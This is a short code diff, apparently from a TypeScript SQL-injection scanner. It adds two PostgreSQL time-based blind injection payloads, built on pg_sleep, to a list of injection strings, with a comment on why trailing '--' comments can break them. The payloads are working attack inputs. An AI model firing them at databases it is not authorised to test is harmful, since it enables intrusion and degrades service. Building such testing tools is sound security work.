@@ -11,6 +11,9 @@ const VALUE_PAYLOADS = [
   "1' OR 1=(SELECT 1 FROM pg_sleep({s}))--",
   "1) OR 1=(SELECT 1 FROM pg_sleep({s}))--",
   "1 OFFSET (SELECT 0 FROM pg_sleep({s}))--",
+  // Without a trailing comment: "--" can cut off later placeholders and turn the payload into a syntax error.
+  "1 OR 1=(SELECT 1 FROM pg_sleep({s}))",
+  "1' OR 1=(SELECT 1 FROM pg_sleep({s})) OR '1'='2",
 ];
 
 const fill = (p: string, s: number) => p.replaceAll("{s}", String(s));
